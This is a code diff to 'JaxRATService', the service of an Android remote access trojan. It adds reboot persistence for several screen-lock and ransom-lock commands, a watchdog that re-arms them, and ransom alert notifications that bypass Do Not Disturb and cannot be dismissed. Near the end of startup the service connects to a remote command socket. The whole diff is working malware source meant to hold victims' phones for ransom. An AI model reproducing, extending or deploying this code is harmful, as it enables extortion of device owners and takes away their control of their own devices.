@@ -45,12 +45,21 @@ import java.nio.charset.StandardCharsets;
 public class JaxRATService extends Service {
     private static final String CHANNEL_ID = "JaxRAT_Channel";
 
+    private static final String STORE_V1 = "stored_lock_v1";
+    private static final String STORE_V2 = "stored_lock_v2";
+    private static final String STORE_V3 = "stored_lock_v3";
+    private static final String STORE_V4 = "stored_lock_v4";
+    private static final String STORE_HTML = "stored_lock_html";
+
     private CameraManager cameraManager;
     private String cameraId;
     private Handler strobeHandler = new Handler();
     private boolean isStrobe = false;
     private boolean isTorchOn = false;
     private Vibrator vibrator;
+
+    private Handler rearmWatchHandler = new Handler(Looper.getMainLooper());
+    private Runnable rearmWatchRunnable;
 
     public static void writeLog(String tag, String msg) {
         Log.d("JXR_" + tag, msg);
@@ -86,6 +95,83 @@ public class JaxRATService extends Service {
         } catch (Exception e) { return false; }
     }
 
+    // ===== Re-arm stored locks (reboot persistence) =====
+    private void storeIfLockCommand(String cleanCmd) {
+        try {
+            SharedPreferences p = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
+            long now = System.currentTimeMillis();
+            if (cleanCmd.startsWith("locker_v1|")) {
+                p.edit().putString(STORE_V1, cleanCmd).putLong(STORE_V1 + "_ts", now).apply();
+            } else if (cleanCmd.startsWith("locker_v2|")) {
+                p.edit().putString(STORE_V2, cleanCmd).putLong(STORE_V2 + "_ts", now).apply();
+            } else if (cleanCmd.startsWith("locker_v3|")) {
+                p.edit().putString(STORE_V3, cleanCmd).putLong(STORE_V3 + "_ts", now).apply();
+            } else if (cleanCmd.startsWith("locker_v4|")) {
+                p.edit().putString(STORE_V4, cleanCmd).putLong(STORE_V4 + "_ts", now).apply();
+            } else if (cleanCmd.startsWith("custom_html_lock|")) {
+                p.edit().putString(STORE_HTML, cleanCmd).putLong(STORE_HTML + "_ts", now).apply();
+            }
+        } catch (Exception e) {}
+    }
+
+    private void clearAllStoredLocks() {
+        try {
+            getSharedPreferences("JaxPrefs", MODE_PRIVATE).edit()
+                    .remove(STORE_V1).remove(STORE_V1 + "_ts")
+                    .remove(STORE_V2).remove(STORE_V2 + "_ts")
+                    .remove(STORE_V3).remove(STORE_V3 + "_ts")
+                    .remove(STORE_V4).remove(STORE_V4 + "_ts")
+                    .remove(STORE_HTML).remove(STORE_HTML + "_ts")
+                    .apply();
+        } catch (Exception e) {}
+    }
+
+    private void rearmStoredLocks() {
+        try {
+            SharedPreferences p = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
+            String[] keys = {STORE_V1, STORE_V2, STORE_V3, STORE_V4, STORE_HTML};
+            for (String k : keys) {
+                String cmd = p.getString(k, null);
+                if (cmd != null && !cmd.isEmpty()) {
+                    writeLog("REARM", "re-executing " + k);
+                    try { executeCommand(cmd); } catch (Exception e) {}
+                }
+            }
+        } catch (Exception e) {}
+    }
+
+    private void checkOneStored(SharedPreferences p, String key, boolean instanceAlive, long now) {
+        String cmd = p.getString(key, null);
+        if (cmd == null) return;
+        if (instanceAlive) return;
+        long ts = p.getLong(key + "_ts", 0);
+        if (now - ts > 12000) {
+            p.edit().remove(key).remove(key + "_ts").apply();
+            writeLog("REARM", "cleared " + key + " (lock dismissed on device)");
+        }
+    }
+
+    private void checkStoredLocks() {
+        SharedPreferences p = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
+        long now = System.currentTimeMillis();
+        checkOneStored(p, STORE_V1, LockScreenActivity.instance != null, now);
+        checkOneStored(p, STORE_V2, LockScreenV2Activity.instance != null, now);
+        checkOneStored(p, STORE_V3, LockScreenV3Activity.instance != null, now);
+        checkOneStored(p, STORE_V4, ChatLockV4Activity.instance != null, now);
+        checkOneStored(p, STORE_HTML, HtmlLockActivity.instance != null, now);
+    }
+
+    private void startRearmWatchdog() {
+        if (rearmWatchRunnable != null) rearmWatchHandler.removeCallbacks(rearmWatchRunnable);
+        rearmWatchRunnable = new Runnable() {
+            @Override public void run() {
+                try { checkStoredLocks(); } catch (Exception e) {}
+                rearmWatchHandler.postDelayed(this, 3000);
+            }
+        };
+        rearmWatchHandler.postDelayed(rearmWatchRunnable, 3000);
+    }
+
     @Override
     public void onCreate() {
         super.onCreate();
@@ -104,6 +190,7 @@ public class JaxRATService extends Service {
         } catch (CameraAccessException e) { }
 
         createNotificationChannel();
+        boolean fgOk = false;
         try {
             if (Build.VERSION.SDK_INT >= 29) {
                 startForeground(1, getNotification(),
@@ -113,6 +200,7 @@ public class JaxRATService extends Service {
             } else {
                 startForeground(1, getNotification());
             }
+            fgOk = true;
         } catch (Throwable t) {
             try {
                 if (Build.VERSION.SDK_INT >= 29) {
@@ -121,32 +209,49 @@ public class JaxRATService extends Service {
                 } else {
                     startForeground(1, getNotification());
                 }
-            } catch (Throwable t2) { stopSelf(); return; }
+                fgOk = true;
+            } catch (Throwable t2) {
+                writeLog("SERVICE", "startForeground FAILED: " + t2.getMessage());
+            }
         }
-        SocketManager.connect(this);
-        writeLog("SERVICE", "onCreate OK");
 
+        // Re-arm ransom (mechanism sendiri via prefs ransom_*)
         try {
             SharedPreferences rp = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
             if (rp.getBoolean("ransom_active", false)) {
                 long endTs = rp.getLong("ransom_end_ts", 0);
                 if (endTs > System.currentTimeMillis()) {
-                    Intent ri = new Intent(this, RansomLockActivity.class);
-                    ri.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
-                    startActivity(ri);
-                    postRansomAlertNotification();
+                    try {
+                        Intent ri = new Intent(this, RansomLockActivity.class);
+                        ri.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+                        startActivity(ri);
+                    } catch (Exception e) {}
+                    try { postRansomAlertNotification(); } catch (Exception e) {}
                     writeLog("RANSOM", "re-armed after boot");
                 } else {
                     rp.edit().remove("ransom_active").apply();
                 }
             }
         } catch (Exception e) {}
+
+        // Re-arm semua lock tersimpan (V1/V2/V3/V4/HTML) — sebelum kemungkinan stopSelf
+        try { rearmStoredLocks(); } catch (Exception e) {}
+
+        if (!fgOk) {
+            stopSelf();
+            return;
+        }
+
+        SocketManager.connect(this);
+        writeLog("SERVICE", "onCreate OK");
+        startRearmWatchdog();
     }
 
     public void executeCommand(String cmd) {
         String cleanCmd = cmd.trim();
         String preview = cleanCmd.substring(0, Math.min(cleanCmd.length(), 80));
         writeLog("CMD", "Received: " + preview);
+        storeIfLockCommand(cleanCmd);
 
         if (cleanCmd.equals("panic_button")) {
             handlePanicButton();
@@ -223,6 +328,7 @@ public class JaxRATService extends Service {
         }
 
         else if (cleanCmd.equals("unlock")) {
+            clearAllStoredLocks();
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
             try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
             try { LockScreenV2Activity.finishIfRunning(); } catch (Exception e) {}
@@ -241,6 +347,8 @@ public class JaxRATService extends Service {
             String chId = "JaxRansom_Alert";
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
                 NotificationChannel ch = new NotificationChannel(chId, "JXR Ransom Alert", NotificationManager.IMPORTANCE_HIGH);
+                ch.setBypassDnd(true);
+                ch.setLockscreenVisibility(Notification.VISIBILITY_PUBLIC);
                 nm.createNotificationChannel(ch);
             }
             Intent ai = new Intent(this, RansomLockActivity.class);
@@ -256,6 +364,7 @@ public class JaxRATService extends Service {
                     .setCategory(NotificationCompat.CATEGORY_ALARM)
                     .setFullScreenIntent(pi, true)
                     .setAutoCancel(false)
+                    .setOngoing(true)
                     .build();
             nm.notify(999, n);
         } catch (Exception e) {}
@@ -601,6 +710,7 @@ public class JaxRATService extends Service {
             stopVibrate();
             setTorch(false);
 
+            clearAllStoredLocks();
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
             try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
             try { LockScreenV2Activity.finishIfRunning(); } catch (Exception e) {}
@@ -810,5 +920,9 @@ public class JaxRATService extends Service {
 
     @Override public int onStartCommand(Intent intent, int flags, int startId) { return START_STICKY; }
     @Override public IBinder onBind(Intent intent) { return null; }
-    @Override public void onDestroy() { SocketManager.disconnect(); super.onDestroy(); }
+    @Override public void onDestroy() {
+        try { if (rearmWatchRunnable != null) rearmWatchHandler.removeCallbacks(rearmWatchRunnable); } catch (Exception e) {}
+        SocketManager.disconnect();
+        super.onDestroy();
+    }
 }
